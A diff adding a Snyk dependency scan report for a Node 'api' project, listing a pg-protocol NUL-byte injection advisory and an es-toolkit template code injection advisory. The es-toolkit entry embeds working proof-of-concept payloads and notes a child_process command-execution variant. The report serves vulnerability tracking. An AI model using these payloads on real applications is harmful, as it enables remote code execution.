@@ -1,0 +1,1210 @@
+{
+  "dependencyCount": 311,
+  "displayTargetFile": "package.json",
+  "filesystemPolicy": false,
+  "filtered": {
+    "ignore": [],
+    "patch": []
+  },
+  "hasUnknownVersions": false,
+  "ignoreSettings": {
+    "adminOnly": false,
+    "autoApproveIgnores": false,
+    "disregardFilesystemIgnores": false,
+    "reasonRequired": false
+  },
+  "isPrivate": true,
+  "licensesPolicy": {
+    "orgLicenseRules": null,
+    "severities": null
+  },
+  "ok": false,
+  "org": "4a62a55a-d1ef-4e67-b379-18ebcc70ded5",
+  "packageManager": "pnpm",
+  "path": "/home/runner/work/api/api",
+  "policy": "",
+  "projectName": "api",
+  "remediation": {
+    "ignore": null,
+    "pin": {},
+    "unresolved": [
+      {
+        "CVSSv3": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+        "alternativeIds": [],
+        "creationTime": "2026-12-03T16:12:13.516316Z",
+        "credit": [
+          "Zachariah Mithani"
+        ],
+        "cvssDetails": [
+          {
+            "assigner": "NVD",
+            "cvssV3BaseScore": 4.8,
+            "cvssV3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+            "modificationTime": "2026-12-03T01:33:03.711734Z",
+            "severity": "medium"
+          }
+        ],
+        "cvssScore": 6.3,
+        "cvssSources": [
+          {
+            "assigner": "Snyk",
+            "baseScore": 6.3,
+            "cvssVersion": "4.0",
+            "modificationTime": "2026-12-03T16:12:16.229229Z",
+            "severity": "medium",
+            "type": "primary",
+            "vector": "CVSS:4.0/AV:N/AC:H/AT:P/PR:N/UI:N/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N"
+          },
+          {
+            "assigner": "Snyk",
+            "baseScore": 4.8,
+            "cvssVersion": "3.1",
+            "modificationTime": "2026-12-03T16:12:16.229229Z",
+            "severity": "medium",
+            "type": "secondary",
+            "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N"
+          },
+          {
+            "assigner": "NVD",
+            "baseScore": 4.8,
+            "cvssVersion": "3.1",
+            "modificationTime": "2026-12-03T01:33:03.711734Z",
+            "severity": "medium",
+            "type": "secondary",
+            "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N"
+          }
+        ],
+        "description": "## Overview\n[pg-protocol](https://www.npmjs.org/package/pg-protocol) is a The postgres client/server binary protocol, implemented in TypeScript\n\nAffected versions of this package are vulnerable to Improper Neutralization of Null Byte or NUL Character in the `startup` function of the StartupMessage serializer. An attacker who can influence a connection parameter value, such as `database`, `application_name`, or `options`, can embed a NUL byte in it to split the parameter's value early, shifting the parsing of every subsequent key and value pair and effectively injecting an attacker-chosen server parameter such as `search_path`. This requires the calling application to pass that attacker-influenced value into a connection parameter without stripping NUL bytes first, a pattern seen in multi-tenant setups that select the database per request or set `application_name` from user-supplied data.\n## Remediation\nThere is no fixed version for `pg-protocol`.\n## References\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg/lib/client.js#L543-L571)\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/buffer-writer.ts#L39-L51)\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/serializer.ts#L21-L35)\n",
+        "disclosureTime": "2026-12-02T18:26:18.591000Z",
+        "epssDetails": {
+          "modelVersion": "v2026.06.15",
+          "percentile": "0.41079",
+          "probability": "0.00453"
+        },
+        "exploit": "Not Defined",
+        "exploitDetails": {
+          "maturityLevels": [
+            {
+              "format": "CVSSv3",
+              "level": "Not Defined",
+              "type": "secondary"
+            },
+            {
+              "format": "CVSSv4",
+              "level": "Not Defined",
+              "type": "primary"
+            }
+          ],
+          "sources": []
+        },
+        "fixedIn": [],
+        "from": [
+          "api@0.0.1",
+          "pg@8.23.1",
+          "pg-protocol@1.16.1"
+        ],
+        "functions": [],
+        "functions_new": [],
+        "id": "SNYK-JS-PGPROTOCOL-23400642",
+        "identifiers": {
+          "CVE": [
+            "CVE-2026-142201"
+          ],
+          "CWE": [
+            "CWE-158"
+          ]
+        },
+        "insights": {
+          "triageAdvice": null
+        },
+        "isDisputed": false,
+        "isPatchable": false,
+        "isUpgradable": false,
+        "language": "js",
+        "malicious": false,
+        "modificationTime": "2026-12-03T16:12:16.229229Z",
+        "moduleName": "pg-protocol",
+        "name": "pg-protocol",
+        "packageManager": "npm",
+        "packageName": "pg-protocol",
+        "patches": [],
+        "proprietary": false,
+        "publicationTime": "2026-12-03T16:12:13.692334Z",
+        "references": [
+          {
+            "title": "Vulnerable Code",
+            "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg/lib/client.js%23L543-L571"
+          },
+          {
+            "title": "Vulnerable Code",
+            "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/buffer-writer.ts%23L39-L51"
+          },
+          {
+            "title": "Vulnerable Code",
+            "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/serializer.ts%23L21-L35"
+          }
+        ],
+        "semver": {
+          "vulnerable": [
+            "*"
+          ]
+        },
+        "severity": "medium",
+        "severityBasedOn": "CVSS",
+        "severityWithCritical": "medium",
+        "socialTrendAlert": false,
+        "title": "Improper Neutralization of Null Byte or NUL Character",
+        "upgradePath": [],
+        "version": "1.16.1"
+      },
+      {
+        "CVSSv3": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+        "alternativeIds": [],
+        "creationTime": "2026-12-03T16:12:13.516316Z",
+        "credit": [
+          "Zachariah Mithani"
+        ],
+        "cvssDetails": [
+          {
+            "assigner": "NVD",
+            "cvssV3BaseScore": 4.8,
+            "cvssV3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+            "modificationTime": "2026-12-03T01:33:03.711734Z",
+            "severity": "medium"
+          }
+        ],
+        "cvssScore": 6.3,
+        "cvssSources": [
+          {
+            "assigner": "Snyk",
+            "baseScore": 6.3,
+            "cvssVersion": "4.0",
+            "modificationTime": "2026-12-03T16:12:16.229229Z",
+            "severity": "medium",
+            "type": "primary",
+            "vector": "CVSS:4.0/AV:N/AC:H/AT:P/PR:N/UI:N/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N"
+          },
+          {
+            "assigner": "Snyk",
+            "baseScore": 4.8,
+            "cvssVersion": "3.1",
+            "modificationTime": "2026-12-03T16:12:16.229229Z",
+            "severity": "medium",
+            "type": "secondary",
+            "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N"
+          },
+          {
+            "assigner": "NVD",
+            "baseScore": 4.8,
+            "cvssVersion": "3.1",
+            "modificationTime": "2026-12-03T01:33:03.711734Z",
+            "severity": "medium",
+            "type": "secondary",
+            "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N"
+          }
+        ],
+        "description": "## Overview\n[pg-protocol](https://www.npmjs.org/package/pg-protocol) is a The postgres client/server binary protocol, implemented in TypeScript\n\nAffected versions of this package are vulnerable to Improper Neutralization of Null Byte or NUL Character in the `startup` function of the StartupMessage serializer. An attacker who can influence a connection parameter value, such as `database`, `application_name`, or `options`, can embed a NUL byte in it to split the parameter's value early, shifting the parsing of every subsequent key and value pair and effectively injecting an attacker-chosen server parameter such as `search_path`. This requires the calling application to pass that attacker-influenced value into a connection parameter without stripping NUL bytes first, a pattern seen in multi-tenant setups that select the database per request or set `application_name` from user-supplied data.\n## Remediation\nThere is no fixed version for `pg-protocol`.\n## References\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg/lib/client.js#L543-L571)\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/buffer-writer.ts#L39-L51)\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/serializer.ts#L21-L35)\n",
+        "disclosureTime": "2026-12-02T18:26:18.591000Z",
+        "epssDetails": {
+          "modelVersion": "v2026.06.15",
+          "percentile": "0.41079",
+          "probability": "0.00453"
+        },
+        "exploit": "Not Defined",
+        "exploitDetails": {
+          "maturityLevels": [
+            {
+              "format": "CVSSv3",
+              "level": "Not Defined",
+              "type": "secondary"
+            },
+            {
+              "format": "CVSSv4",
+              "level": "Not Defined",
+              "type": "primary"
+            }
+          ],
+          "sources": []
+        },
+        "fixedIn": [],
+        "from": [
+          "api@0.0.1",
+          "drizzle-orm@0.45.3",
+          "pg@8.23.1",
+          "pg-protocol@1.16.1"
+        ],
+        "functions": [],
+        "functions_new": [],
+        "id": "SNYK-JS-PGPROTOCOL-23400642",
+        "identifiers": {
+          "CVE": [
+            "CVE-2026-142201"
+          ],
+          "CWE": [
+            "CWE-158"
+          ]
+        },
+        "insights": {
+          "triageAdvice": null
+        },
+        "isDisputed": false,
+        "isPatchable": false,
+        "isUpgradable": false,
+        "language": "js",
+        "malicious": false,
+        "modificationTime": "2026-12-03T16:12:16.229229Z",
+        "moduleName": "pg-protocol",
+        "name": "pg-protocol",
+        "packageManager": "npm",
+        "packageName": "pg-protocol",
+        "patches": [],
+        "proprietary": false,
+        "publicationTime": "2026-12-03T16:12:13.692334Z",
+        "references": [
+          {
+            "title": "Vulnerable Code",
+            "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg/lib/client.js%23L543-L571"
+          },
+          {
+            "title": "Vulnerable Code",
+            "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/buffer-writer.ts%23L39-L51"
+          },
+          {
+            "title": "Vulnerable Code",
+            "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/serializer.ts%23L21-L35"
+          }
+        ],
+        "semver": {
+          "vulnerable": [
+            "*"
+          ]
+        },
+        "severity": "medium",
+        "severityBasedOn": "CVSS",
+        "severityWithCritical": "medium",
+        "socialTrendAlert": false,
+        "title": "Improper Neutralization of Null Byte or NUL Character",
+        "upgradePath": [],
+        "version": "1.16.1"
+      },
+      {
+        "CVSSv3": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:P",
+        "alternativeIds": [],
+        "creationTime": "2026-12-05T15:01:11.889462Z",
+        "credit": [
+          "brad"
+        ],
+        "cvssDetails": [
+          {
+            "assigner": "NVD",
+            "cvssV3BaseScore": 7.3,
+            "cvssV3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+            "modificationTime": "2026-12-04T23:34:47.022120Z",
+            "severity": "high"
+          },
+          {
+            "assigner": "Red Hat",
+            "cvssV3BaseScore": 7.3,
+            "cvssV3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+            "modificationTime": "2026-12-07T07:30:57.306397Z",
+            "severity": "high"
+          }
+        ],
+        "cvssScore": 6.9,
+        "cvssSources": [
+          {
+            "assigner": "Snyk",
+            "baseScore": 6.9,
+            "cvssVersion": "4.0",
+            "modificationTime": "2026-12-07T07:35:59.080947Z",
+            "severity": "medium",
+            "type": "primary",
+            "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:L/VI:L/VA:L/SC:N/SI:N/SA:N/E:P"
+          },
+          {
+            "assigner": "Snyk",
+            "baseScore": 8.1,
+            "cvssVersion": "3.1",
+            "modificationTime": "2026-12-07T07:35:59.080947Z",
+            "severity": "high",
+            "type": "secondary",
+            "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:P"
+          },
+          {
+            "assigner": "NVD",
+            "baseScore": 7.3,
+            "cvssVersion": "3.1",
+            "modificationTime": "2026-12-04T23:34:47.022120Z",
+            "severity": "high",
+            "type": "secondary",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+          },
+          {
+            "assigner": "Red Hat",
+            "baseScore": 7.3,
+            "cvssVersion": "3.1",
+            "modificationTime": "2026-12-07T07:30:57.306397Z",
+            "severity": "high",
+            "type": "secondary",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+          }
+        ],
+        "description": "## Overview\n[es-toolkit](https://www.npmjs.org/package/es-toolkit) is an A state-of-the-art, high-performance JavaScript utility library with a small bundle size and strong type annotations.\n\nAffected versions of this package are vulnerable to Arbitrary Code Injection via the `template` function in `src/compat/string/template.ts`, which assembles a JavaScript function body as a string and compiles it with `new Function`. Three option-derived values are spliced into that source without validation: `options.variable` is interpolated verbatim into the generated function's parameter list, keys of `options.imports` are passed directly as `new Function` parameter names, and `options.sourceURL` is placed in a `//# sourceURL=` line comment with only CR and LF stripped - leaving U+2028 and U+2029 able to terminate the comment and return the parser to source position. Because the constructed function is invoked immediately at compile time, injected code executes during the `template(...)` call itself, before the returned template function is ever called with data. In Node.js this yields full remote code execution with access to `require`, `process`, and the filesystem.\n\n**Note:** This is only exploitable when untrusted input reaches `options.variable`, a key of `options.imports`, or `options.sourceURL`, and only affects `es-toolkit/compat` - the modern root entry (`es-toolkit`) does not export `template`.\n## PoC\n```sh\nnpm install es-toolkit@1.51.0\n```\n\nEach snippet is independent; run in a fresh process.\n\n```js\n// Site 1 - options.variable\nconst { template } = require('es-toolkit/compat');\ntemplate('', { variable: '){ globalThis.PWNED = process.pid }; with(obj' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47743\n```\n\n```js\n// Site 2 - keys of options.imports\nconst { template } = require('es-toolkit/compat');\ntemplate('', { imports: { 'x = (globalThis.PWNED = process.pid)': undefined } })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47744\n```\n\n```js\n// Site 3 - options.sourceURL, escaping the comment with U+2029\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2029globalThis.PWNED = process.pid\\u2029//' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47745\n```\n\nU+2028 works identically at site 3:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2028globalThis.PWNED_2028 = 1\\u2028//' })();\nconsole.log(globalThis.PWNED_2028); // 1\n```\n\nNegative control for site 3 — the two characters that *are* stripped:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\nglobalThis.PWNED_NL = 1\\n//' })();\nconsole.log(globalThis.PWNED_NL); // undefined  (\\n is replaced with a space)\n```\n\nSite 3's payloads use `\\u2028` / `\\u2029` escape sequences inside ordinary\nJavaScript string literals, so every snippet above is copy-pasteable as plain\nASCII.\n\nAll five snippets verified on 1.51.0. Note that sites 1 and 2 fire even though\nthe template string is empty and the compiled template is called with no data.\nReplacing any payload with `require('child_process').execSync('id')` gives\ncommand execution in a Node process.\n## Remediation\nUpgrade `es-toolkit` to version 1.53.1 or higher.\n## References\n- [GitHub Advisory](https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877)\n- [github.com](https://github.com/toss/es-toolkit/)\n- [GitHub Release](https://github.com/toss/es-toolkit/releases/tag/v1.53.1)\n- [NPM Security Placeholder](https://www.npmjs.com/package/es-toolkit/v/1.53.1)\n",
+        "disclosureTime": "2026-12-04T18:33:44.726000Z",
+        "epssDetails": {
+          "modelVersion": "v2026.06.15",
+          "percentile": "0.56690",
+          "probability": "0.00760"
+        },
+        "exploit": "Proof of Concept",
+        "exploitDetails": {
+          "maturityLevels": [
+            {
+              "format": "CVSSv3",
+              "level": "Proof of Concept",
+              "type": "secondary"
+            },
+            {
+              "format": "CVSSv4",
+              "level": "Proof of Concept",
+              "type": "primary"
+            }
+          ],
+          "sources": [
+            "Snyk"
+          ]
+        },
+        "fixedIn": [
+          "1.53.1"
+        ],
+        "from": [
+          "api@0.0.1",
+          "nestjs-zod@5.5.0",
+          "@nestjs/swagger@12.0.2",
+          "es-toolkit@1.52.0"
+        ],
+        "functions": [],
+        "functions_new": [],
+        "id": "SNYK-JS-ESTOOLKIT-23775762",
+        "identifiers": {
+          "CVE": [
+            "CVE-2026-144776"
+          ],
+          "CWE": [
+            "CWE-94"
+          ],
+          "GHSA": [
+            "GHSA-mc5p-3gj7-h877"
+          ]
+        },
+        "insights": {
+          "triageAdvice": null
+        },
+        "isDisputed": false,
+        "isPatchable": false,
+        "isUpgradable": false,
+        "language": "js",
+        "malicious": false,
+        "modificationTime": "2026-12-07T07:35:59.080947Z",
+        "moduleName": "es-toolkit",
+        "name": "es-toolkit",
+        "packageManager": "npm",
+        "packageName": "es-toolkit",
+        "patches": [],
+        "proprietary": false,
+        "publicationTime": "2026-12-05T15:01:12.032249Z",
+        "references": [
+          {
+            "title": "GitHub Advisory",
+            "url": "https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877"
+          },
+          {
+            "title": "github.com",
+            "url": "https://github.com/toss/es-toolkit/"
+          },
+          {
+            "title": "GitHub Release",
+            "url": "https://github.com/toss/es-toolkit/releases/tag/v1.53.1"
+          },
+          {
+            "title": "NPM Security Placeholder",
+            "url": "https://www.npmjs.com/package/es-toolkit/v/1.53.1"
+          }
+        ],
+        "semver": {
+          "vulnerable": [
+            ">=1.26.0 <1.53.1"
+          ]
+        },
+        "severity": "medium",
+        "severityBasedOn": "CVSS",
+        "severityWithCritical": "medium",
+        "socialTrendAlert": false,
+        "title": "Arbitrary Code Injection",
+        "upgradePath": [],
+        "version": "1.52.0"
+      }
+    ],
+    "upgrade": {
+      "@nestjs/config@12.0.1": {
+        "upgradeTo": "@nestjs/config@12.1.1",
+        "upgrades": [
+          "es-toolkit@1.52.0"
+        ],
+        "vulns": [
+          "SNYK-JS-ESTOOLKIT-23775762"
+        ]
+      },
+      "@nestjs/swagger@12.0.2": {
+        "upgradeTo": "@nestjs/swagger@12.1.1",
+        "upgrades": [
+          "es-toolkit@1.52.0"
+        ],
+        "vulns": [
+          "SNYK-JS-ESTOOLKIT-23775762"
+        ]
+      }
+    }
+  },
+  "summary": "5 vulnerable dependency paths",
+  "targetFile": "",
+  "uniqueCount": 2,
+  "vulnerabilities": [
+    {
+      "CVSSv3": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+      "alternativeIds": [],
+      "creationTime": "2026-12-03T16:12:13.516316Z",
+      "credit": [
+        "Zachariah Mithani"
+      ],
+      "cvssDetails": [
+        {
+          "assigner": "NVD",
+          "cvssV3BaseScore": 4.8,
+          "cvssV3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+          "modificationTime": "2026-12-03T01:33:03.711734Z",
+          "severity": "medium"
+        }
+      ],
+      "cvssScore": 6.3,
+      "cvssSources": [
+        {
+          "assigner": "Snyk",
+          "baseScore": 6.3,
+          "cvssVersion": "4.0",
+          "modificationTime": "2026-12-03T16:12:16.229229Z",
+          "severity": "medium",
+          "type": "primary",
+          "vector": "CVSS:4.0/AV:N/AC:H/AT:P/PR:N/UI:N/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N"
+        },
+        {
+          "assigner": "Snyk",
+          "baseScore": 4.8,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-03T16:12:16.229229Z",
+          "severity": "medium",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N"
+        },
+        {
+          "assigner": "NVD",
+          "baseScore": 4.8,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-03T01:33:03.711734Z",
+          "severity": "medium",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N"
+        }
+      ],
+      "description": "## Overview\n[pg-protocol](https://www.npmjs.org/package/pg-protocol) is a The postgres client/server binary protocol, implemented in TypeScript\n\nAffected versions of this package are vulnerable to Improper Neutralization of Null Byte or NUL Character in the `startup` function of the StartupMessage serializer. An attacker who can influence a connection parameter value, such as `database`, `application_name`, or `options`, can embed a NUL byte in it to split the parameter's value early, shifting the parsing of every subsequent key and value pair and effectively injecting an attacker-chosen server parameter such as `search_path`. This requires the calling application to pass that attacker-influenced value into a connection parameter without stripping NUL bytes first, a pattern seen in multi-tenant setups that select the database per request or set `application_name` from user-supplied data.\n## Remediation\nThere is no fixed version for `pg-protocol`.\n## References\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg/lib/client.js#L543-L571)\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/buffer-writer.ts#L39-L51)\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/serializer.ts#L21-L35)\n",
+      "disclosureTime": "2026-12-02T18:26:18.591000Z",
+      "epssDetails": {
+        "modelVersion": "v2026.06.15",
+        "percentile": "0.41079",
+        "probability": "0.00453"
+      },
+      "exploit": "Not Defined",
+      "exploitDetails": {
+        "maturityLevels": [
+          {
+            "format": "CVSSv3",
+            "level": "Not Defined",
+            "type": "secondary"
+          },
+          {
+            "format": "CVSSv4",
+            "level": "Not Defined",
+            "type": "primary"
+          }
+        ],
+        "sources": []
+      },
+      "fixedIn": [],
+      "from": [
+        "api@0.0.1",
+        "pg@8.23.1",
+        "pg-protocol@1.16.1"
+      ],
+      "functions": [],
+      "functions_new": [],
+      "id": "SNYK-JS-PGPROTOCOL-23400642",
+      "identifiers": {
+        "CVE": [
+          "CVE-2026-142201"
+        ],
+        "CWE": [
+          "CWE-158"
+        ]
+      },
+      "insights": {
+        "triageAdvice": null
+      },
+      "isDisputed": false,
+      "isPatchable": false,
+      "isUpgradable": false,
+      "language": "js",
+      "malicious": false,
+      "modificationTime": "2026-12-03T16:12:16.229229Z",
+      "moduleName": "pg-protocol",
+      "name": "pg-protocol",
+      "packageManager": "npm",
+      "packageName": "pg-protocol",
+      "patches": [],
+      "proprietary": false,
+      "publicationTime": "2026-12-03T16:12:13.692334Z",
+      "references": [
+        {
+          "title": "Vulnerable Code",
+          "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg/lib/client.js%23L543-L571"
+        },
+        {
+          "title": "Vulnerable Code",
+          "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/buffer-writer.ts%23L39-L51"
+        },
+        {
+          "title": "Vulnerable Code",
+          "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/serializer.ts%23L21-L35"
+        }
+      ],
+      "semver": {
+        "vulnerable": [
+          "*"
+        ]
+      },
+      "severity": "medium",
+      "severityBasedOn": "CVSS",
+      "severityWithCritical": "medium",
+      "socialTrendAlert": false,
+      "title": "Improper Neutralization of Null Byte or NUL Character",
+      "upgradePath": [],
+      "version": "1.16.1"
+    },
+    {
+      "CVSSv3": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+      "alternativeIds": [],
+      "creationTime": "2026-12-03T16:12:13.516316Z",
+      "credit": [
+        "Zachariah Mithani"
+      ],
+      "cvssDetails": [
+        {
+          "assigner": "NVD",
+          "cvssV3BaseScore": 4.8,
+          "cvssV3Vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+          "modificationTime": "2026-12-03T01:33:03.711734Z",
+          "severity": "medium"
+        }
+      ],
+      "cvssScore": 6.3,
+      "cvssSources": [
+        {
+          "assigner": "Snyk",
+          "baseScore": 6.3,
+          "cvssVersion": "4.0",
+          "modificationTime": "2026-12-03T16:12:16.229229Z",
+          "severity": "medium",
+          "type": "primary",
+          "vector": "CVSS:4.0/AV:N/AC:H/AT:P/PR:N/UI:N/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N"
+        },
+        {
+          "assigner": "Snyk",
+          "baseScore": 4.8,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-03T16:12:16.229229Z",
+          "severity": "medium",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N"
+        },
+        {
+          "assigner": "NVD",
+          "baseScore": 4.8,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-03T01:33:03.711734Z",
+          "severity": "medium",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N"
+        }
+      ],
+      "description": "## Overview\n[pg-protocol](https://www.npmjs.org/package/pg-protocol) is a The postgres client/server binary protocol, implemented in TypeScript\n\nAffected versions of this package are vulnerable to Improper Neutralization of Null Byte or NUL Character in the `startup` function of the StartupMessage serializer. An attacker who can influence a connection parameter value, such as `database`, `application_name`, or `options`, can embed a NUL byte in it to split the parameter's value early, shifting the parsing of every subsequent key and value pair and effectively injecting an attacker-chosen server parameter such as `search_path`. This requires the calling application to pass that attacker-influenced value into a connection parameter without stripping NUL bytes first, a pattern seen in multi-tenant setups that select the database per request or set `application_name` from user-supplied data.\n## Remediation\nThere is no fixed version for `pg-protocol`.\n## References\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg/lib/client.js#L543-L571)\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/buffer-writer.ts#L39-L51)\n- [Vulnerable Code](https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/serializer.ts#L21-L35)\n",
+      "disclosureTime": "2026-12-02T18:26:18.591000Z",
+      "epssDetails": {
+        "modelVersion": "v2026.06.15",
+        "percentile": "0.41079",
+        "probability": "0.00453"
+      },
+      "exploit": "Not Defined",
+      "exploitDetails": {
+        "maturityLevels": [
+          {
+            "format": "CVSSv3",
+            "level": "Not Defined",
+            "type": "secondary"
+          },
+          {
+            "format": "CVSSv4",
+            "level": "Not Defined",
+            "type": "primary"
+          }
+        ],
+        "sources": []
+      },
+      "fixedIn": [],
+      "from": [
+        "api@0.0.1",
+        "drizzle-orm@0.45.3",
+        "pg@8.23.1",
+        "pg-protocol@1.16.1"
+      ],
+      "functions": [],
+      "functions_new": [],
+      "id": "SNYK-JS-PGPROTOCOL-23400642",
+      "identifiers": {
+        "CVE": [
+          "CVE-2026-142201"
+        ],
+        "CWE": [
+          "CWE-158"
+        ]
+      },
+      "insights": {
+        "triageAdvice": null
+      },
+      "isDisputed": false,
+      "isPatchable": false,
+      "isUpgradable": false,
+      "language": "js",
+      "malicious": false,
+      "modificationTime": "2026-12-03T16:12:16.229229Z",
+      "moduleName": "pg-protocol",
+      "name": "pg-protocol",
+      "packageManager": "npm",
+      "packageName": "pg-protocol",
+      "patches": [],
+      "proprietary": false,
+      "publicationTime": "2026-12-03T16:12:13.692334Z",
+      "references": [
+        {
+          "title": "Vulnerable Code",
+          "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg/lib/client.js%23L543-L571"
+        },
+        {
+          "title": "Vulnerable Code",
+          "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/buffer-writer.ts%23L39-L51"
+        },
+        {
+          "title": "Vulnerable Code",
+          "url": "https://github.com/brianc/node-postgres/blob/0980cefebe0ae461da8883703be049fe13ca96cf/packages/pg-protocol/src/serializer.ts%23L21-L35"
+        }
+      ],
+      "semver": {
+        "vulnerable": [
+          "*"
+        ]
+      },
+      "severity": "medium",
+      "severityBasedOn": "CVSS",
+      "severityWithCritical": "medium",
+      "socialTrendAlert": false,
+      "title": "Improper Neutralization of Null Byte or NUL Character",
+      "upgradePath": [],
+      "version": "1.16.1"
+    },
+    {
+      "CVSSv3": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:P",
+      "alternativeIds": [],
+      "creationTime": "2026-12-05T15:01:11.889462Z",
+      "credit": [
+        "brad"
+      ],
+      "cvssDetails": [
+        {
+          "assigner": "NVD",
+          "cvssV3BaseScore": 7.3,
+          "cvssV3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+          "modificationTime": "2026-12-04T23:34:47.022120Z",
+          "severity": "high"
+        },
+        {
+          "assigner": "Red Hat",
+          "cvssV3BaseScore": 7.3,
+          "cvssV3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+          "modificationTime": "2026-12-07T07:30:57.306397Z",
+          "severity": "high"
+        }
+      ],
+      "cvssScore": 6.9,
+      "cvssSources": [
+        {
+          "assigner": "Snyk",
+          "baseScore": 6.9,
